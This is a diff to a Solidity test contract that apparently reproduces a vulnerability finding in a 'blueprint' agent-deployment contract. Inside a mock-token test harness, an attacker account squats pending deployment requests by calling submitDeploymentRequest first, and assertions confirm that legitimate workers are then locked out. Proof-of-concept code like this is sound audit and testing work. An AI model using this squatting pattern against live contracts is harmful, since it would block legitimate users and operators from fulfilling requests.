@@ -1,11 +1,26 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_213_L02_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xBEEF);
-    address constant ATTACKER = address(0xBAD);
-    address constant WORKER = address(0xCAFE);
+    address internal constant USER = address(0xBEEF01);
+    address internal constant WORKER1 = address(0xB0B10001);
+    address internal constant WORKER2 = address(0xB0B10002);
+    address internal constant ATTACKER = address(0xBAD00001);
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(USER, 1000e18);
+        vm.prank(USER);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _createRequest(bytes32 pid, string memory proposal) private returns (bytes32 reqId) {
+        vm.prank(USER);
+        reqId = blueprint.createAgentWithToken(pid, proposal, address(0), "https://srv", address(mockToken));
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
@@ -14,47 +29,35 @@ contract Exploit_213_L02_r1 is ExhibitHarness {
 
         _setupPayment();
 
-        bytes32 projA = keccak256("projA");
-        bytes32 projB = keccak256("projB");
-        bytes32 reqA = _createRequest(projA);
-        bytes32 reqB = _createRequest(projB);
+        bytes32 req1 = _createRequest(bytes32(uint256(1)), "proposal-1");
+        bytes32 req2 = _createRequest(bytes32(uint256(2)), "proposal-2");
+        bytes32 req3 = _createRequest(bytes32(uint256(3)), "proposal-3");
 
-        vm.prank(WORKER);
+        // Probe before: a legitimate worker claims request 1 successfully.
+        vm.prank(WORKER1);
         bool okBefore = _probe(
-            "workerAccept",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projA, reqA)
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, bytes32(uint256(1)), req1)
         );
-        assertTrue(okBefore, "before probe failed");
+        assertTrue(okBefore, "legit claim should succeed before attack");
 
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(projB, reqB);
+        // Attacker batch-squats requests 2 and 3 in one transaction/block.
+        vm.startPrank(ATTACKER);
+        blueprint.submitDeploymentRequest(bytes32(uint256(2)), req2);
+        blueprint.submitDeploymentRequest(bytes32(uint256(3)), req3);
+        vm.stopPrank();
 
-        vm.prank(WORKER);
+        // Probe after: a fresh legitimate worker cannot claim request 2.
+        vm.prank(WORKER2);
         bool okAfter = _probe(
-            "workerAccept",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projB, reqB)
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, bytes32(uint256(2)), req2)
         );
-        assertFalse(okAfter, "after probe succeeded");
-    }
+        assertFalse(okAfter, "fresh legit claim should be blocked by squatter");
 
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(VICTIM, 1000e18);
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createRequest(bytes32 proj) private returns (bytes32) {
-        vm.prank(VICTIM);
-        return blueprint.createAgentWithToken(
-            proj,
-            "base64Proposal",
-            address(0),
-            "serverURL",
-            address(mockToken)
-        );
+        (, address assignedWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(assignedWorker, ATTACKER, "attacker should own the request");
     }
 }
